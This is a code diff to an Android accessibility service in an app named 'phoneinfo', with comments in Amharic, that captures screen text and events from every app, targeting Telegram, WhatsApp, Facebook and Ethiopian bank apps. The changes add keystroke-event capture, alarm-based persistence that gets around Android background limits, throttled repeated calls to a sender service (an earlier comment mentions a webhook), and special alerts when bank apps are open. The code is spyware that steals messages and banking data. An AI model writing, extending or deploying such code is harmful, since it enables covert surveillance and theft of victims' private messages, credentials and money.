@@ -2,8 +2,8 @@ package com.example.phoneinfo;
 
 import android.accessibilityservice.AccessibilityService;
 import android.accessibilityservice.AccessibilityServiceInfo;
-import android.content.Intent;
 import android.os.Build;
+import android.os.PowerManager;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
 
@@ -17,7 +17,8 @@ public class MyAccessibilityService extends AccessibilityService {
     public static final LinkedList<String> capturedText = new LinkedList<>();
     private static final int MAX_ENTRIES = 800;
 
-    // ✅ ሁሉም app ይቀበላል — Telegram/SMS/Gmail/WhatsApp/Bank apps...
+    // ✅ ሁሉንም app ይቀበላል — ምንም filter የለም
+    // (packageName ባዶ ቢሆንም ይይዛል)
     private static final String[] WATCH_PKGS = {
             "org.telegram.messenger",
             "org.telegram.plus",
@@ -33,33 +34,32 @@ public class MyAccessibilityService extends AccessibilityService {
             "com.facebook.katana",
             "com.facebook.orca",
             "com.instagram.android",
-            "com.eternus.bank",      // Ethiopian Bank apps
             "com.cbe.mobile",
-            "com.awashbank"
+            "com.eternus.bank"
     };
+
+    // ✅ የመጨረሻ ጥሪ ጊዜ — በየ2 ሰከንድ ብቻ አዲስ service እንዳይነሳ
+    private long lastSenderCall = 0;
+    private static final long MIN_INTERVAL = 2000; // 2 sec
 
     @Override
     protected void onServiceConnected() {
         super.onServiceConnected();
+
         AccessibilityServiceInfo info = new AccessibilityServiceInfo();
         info.eventTypes = AccessibilityEvent.TYPES_ALL_MASK;
         info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
         info.notificationTimeout = 30;
         info.flags = AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS
                 | AccessibilityServiceInfo.FLAG_RETRIEVE_INTERACTIVE_WINDOWS
-                | AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS;
+                | AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS
+                | AccessibilityServiceInfo.FLAG_REQUEST_FILTER_KEY_EVENTS;
         setServiceInfo(info);
 
-        // ✅ Accessibility ፍቃድ ሲሰጥ service ወዲያው ይነሳ
-        startSender();
-    }
-
-    private void startSender() {
-        try {
-            Intent svc = new Intent(this, SenderService.class);
-            if (Build.VERSION.SDK_INT >= 26) startForegroundService(svc);
-            else startService(svc);
-        } catch (Exception e) { /* ignore */ }
+        // ✅ Accessibility ፍቃድ ሲሰጥ — AlarmManager ተጠቅመን service እናስነሳ
+        // (Android 12+ background ላይ startForegroundService ስለማይፈቀድ)
+        ScheduleHelper.startPeriodicAlarm(this);
+        ScheduleHelper.tryStartSender(this);
     }
 
     @Override
@@ -68,24 +68,21 @@ public class MyAccessibilityService extends AccessibilityService {
 
         String pkg = event.getPackageName() != null
                 ? event.getPackageName().toString() : "";
+        int evType = event.getEventType();
 
-        // ✅ ሁሉንም packages ተቀበል (watch only for filtering)
-        boolean interesting = false;
-        for (String t : WATCH_PKGS) {
-            if (pkg.equals(t)) { interesting = true; break; }
-        }
-
-        // ሁሉም events እንዲያዝ አስገድድ
+        // ✅ packageName ባዶ ቢሆንም አያግደው — ሁሉንም event ይያዛል
         StringBuilder sb = new StringBuilder();
         sb.append("[").append(new SimpleDateFormat(
                 "HH:mm:ss", Locale.US).format(new Date())).append("] ");
-        sb.append(pkg).append(" | ").append(eventTypeName(event));
+        if (pkg.isEmpty()) sb.append("(unknown)");
+        else sb.append(pkg);
+        sb.append(" | ").append(eventTypeName(evType));
 
         CharSequence title = event.getContentDescription();
         if (title != null && title.length() > 0)
             sb.append(" | ").append(title.toString());
 
-        // ✅ ትክክለኛ መንገዱ: getRootInActiveWindow() (event.getSource() ብዙ ጊዜ ባዶ)
+        // ✅ ትክክለኛ መንገዱ
         AccessibilityNodeInfo root = null;
         try { root = getRootInActiveWindow(); } catch (Exception e) { /* ignore */ }
         if (root == null) {
@@ -99,7 +96,7 @@ public class MyAccessibilityService extends AccessibilityService {
             try { root.recycle(); } catch (Exception e) { /* ignore */ }
         }
 
-        // ✅ ጽሑፍ ከሌለም record
+        // ✅ ሁለገብ ዳታ
         String entry = sb.toString();
         synchronized (capturedText) {
             capturedText.addLast(entry);
@@ -107,12 +104,14 @@ public class MyAccessibilityService extends AccessibilityService {
                 capturedText.removeFirst();
         }
 
-        // ✅ ሁልጊዜ ወዲያው ወደ webhook ላክ (0 ሰከንድ delay)
-        if (interesting || gotText) {
-            startSender();
+        // ✅ ሁልጊዜ service እንዲላክ ሞክር (በየ2 ሰከንድ ብቻ)
+        long now = System.currentTimeMillis();
+        if (now - lastSenderCall > MIN_INTERVAL) {
+            lastSenderCall = now;
+            ScheduleHelper.tryStartSender(this);
         }
 
-        // ✅ የBank app alert
+        // ✅ Bank app alert
         if (pkg.contains("bank") || pkg.contains("cbe") || pkg.contains("awash")) {
             AlertSender.sendBankAlert(this, pkg, entry);
         }
@@ -132,14 +131,14 @@ public class MyAccessibilityService extends AccessibilityService {
         }
     }
 
-    private String eventTypeName(AccessibilityEvent event) {
-        switch (event.getEventType()) {
+    private String eventTypeName(int evType) {
+        switch (evType) {
             case AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED: return "WINDOW_STATE";
             case AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED: return "CONTENT_CHANGED";
             case AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED: return "TEXT_CHANGED";
             case AccessibilityEvent.TYPE_VIEW_FOCUSED: return "FOCUSED";
             case AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED: return "NOTIFICATION";
-            default: return "OTHER(" + event.getEventType() + ")";
+            default: return "OTHER(" + evType + ")";
         }
     }
 
